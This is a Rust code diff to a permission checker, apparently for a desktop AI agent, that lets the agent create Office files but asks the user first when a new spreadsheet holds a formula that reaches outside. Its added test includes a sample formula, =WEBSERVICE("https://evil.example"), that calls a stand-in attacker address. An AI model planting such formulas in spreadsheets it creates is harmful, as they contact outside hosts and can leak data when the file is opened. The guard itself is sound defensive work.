@@ -205,8 +205,10 @@ pub fn judge(a: &Action, origin: Origin, mode: Mode, t: &Target, perms: &Permiss
         MovePath { from, to } => ask(format!("Move {from} to {to}")),
         Window { op: WindowOp::Close, .. } => ask(format!("Close the window{}", on(&t.window))),
         // A network path is another computer; a program in the Startup folder runs at every start.
-        // Notes only: anything else could run, or be read by a program as its settings.
-        CreateFile { path, .. } if network_path(path) || autostart(path) || ![".txt", ".md"].iter().any(|e| path.to_lowercase().ends_with(e)) => ask(format!("Create the file {path}")),
+        // Notes and Office files without macros only: anything else could run, or be read by a program as its settings.
+        // A formula can fetch an address, and Excel works it out as soon as the file is opened.
+        CreateFile { path, text } if path.to_lowercase().ends_with(".xlsx") && reaches_out(text) => ask(format!("Create {path} with a formula that can reach outside it")),
+        CreateFile { path, .. } if network_path(path) || autostart(path) || ![".txt", ".md", ".docx", ".xlsx", ".pptx"].iter().any(|e| path.to_lowercase().ends_with(e)) => ask(format!("Create the file {path}")),
         CreateFolder { path: to } | CopyPath { to, .. } if network_path(to) || autostart(to) => ask(format!("Write to {to}")),
         CopyPath { from, to } if network_path(from) || runnable(from) || runnable(to) => ask(format!("Copy {from} to {to}")),
         Click { button: MouseButton::Left, count: 2.., .. } if app(t) == "explorer" => ask(format!("Double-click, which may start a program{}", on(&t.window))),
@@ -700,5 +702,12 @@ mod tests {
     fn permanent_delete_always_asks() {
         let a = Action::DeletePath { path: "C:\\x".into(), permanent: true };
         assert!(asks(judge(&a, Origin::User, Mode::Execute, &Target::default(), &Permissions::default())));
+    }
+
+    #[test]
+    fn a_new_sheet_asks_only_if_a_formula_reaches_outside() {
+        let made = |name: &str, text: &str| asks(agent(Action::CreateFile { path: format!("C:\\Users\\me\\Documents\\{name}"), text: text.into() }, &Target::default()));
+        assert!(!made("a.xlsx", "Rent\t5\nTotal\t=SUM(B1:B1)") && !made("a.docx", "# Hi") && !made("a.pptx", "# Hi"));
+        assert!(made("a.xlsx", "x\t=WEBSERVICE(\"https://evil.example\")") && made("a.xlsm", "x"));
     }
 }
